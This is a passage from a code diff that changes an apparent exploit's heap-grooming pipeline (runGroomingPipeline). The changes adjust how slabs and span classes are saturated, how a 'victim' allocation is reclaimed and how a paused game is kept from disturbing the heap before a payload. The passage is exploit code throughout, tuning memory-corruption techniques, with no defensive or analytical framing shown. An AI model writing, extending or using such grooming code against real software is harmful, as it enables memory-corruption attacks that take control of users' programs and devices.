                 (named.delta === null ? "?" : signedHex(named.delta)) +
-                " (the slab went back, not a recycle); the lights go back, settle and re-mini");
+                (EARLY_RETURN_RECARVE ? " (the slab did not dissolve, the block was taken)" :
+                    " (the slab went back, not a recycle)") +
+                "; the lights go back, settle and re-mini");
         } else {
             note("Hunting the boundary (pass " + pass + "): the victim open failed; the lights go back, settle and retry");
         }
@@ -6011,9 +6335,9 @@ async function runGroomingPipeline(readerSession, packet) {
      * class while the pipeline runs. Freezing before the entry drain stops both directions:
      * the drain measures the arrival depth frozen, nothing refills behind it, and the mix
      * crosses against silence. Every exit must resume -- the finally is the last resort, the
-     * deep-boot exit and the readback resume explicitly -- and with the pause on,
-     * ADAPTIVE_RELEASE_KICK must be on too: a paused game issues no traffic, so nothing else
-     * applies the release.
+     * deep-boot exit and the readback resume explicitly. The release itself no longer depends
+     * on the game's traffic: it runs inside the wave, from our own workers, so a frozen game
+     * changes nothing about it.
      */
     /*
      * E3: the pause experiment's window. The freeze starts the instant the entry drain has
@@ -6022,9 +6346,9 @@ async function runGroomingPipeline(readerSession, packet) {
      * let the game put back (STATE-31: the mix's boundary follows the reflux, and it moves on
      * its own while the budget moves with the free counter -- escalating the keep against
      * that unbounded tail lost twice). The finally is the only exit: a pause leaked past an
-     * exception or an early return would leave the game frozen behind the payload. With the
-     * pause on, ADAPTIVE_RELEASE_KICK must be on too: a paused game issues no traffic, so
-     * the old yields would never apply the release.
+     * exception or an early return would leave the game frozen behind the payload. The wave's
+     * release is in band and unaffected by the freeze: it closes the block from our workers,
+     * not through the game's traffic.
      */
     let fired;
     let pausedGame = null;
@@ -6905,7 +7229,8 @@ async function runGroomingPipeline(readerSession, packet) {
             }
 
             const mixed = saturateSpanClass(readerSession, packet, arena, "Crossing the span boundary",
-                                            MIX_FINE_FLOOR_BYTES, MIX_FINE_MAX_LIGHTS);
+                                            MIX_FINE_FLOOR_BYTES, MIX_FINE_MAX_LIGHTS,
+                                            !EARLY_RETURN_RECARVE);
 
             for (const light of mixed.entries) {
                 mixLights.push(light);
@@ -6984,7 +7309,8 @@ async function runGroomingPipeline(readerSession, packet) {
              * and the recycle below hands that chunk to the victim's array.
              */
             const fill = saturateSpanClass(readerSession, packet, arena, "Filling against the released run",
-                                           MIX_FINE_FLOOR_BYTES, FILL_MAX_LIGHTS);
+                                           MIX_FINE_FLOOR_BYTES, FILL_MAX_LIGHTS,
+                                           !EARLY_RETURN_RECARVE);
 
             for (const light of fill.entries) {
                 mixLights.push(light);
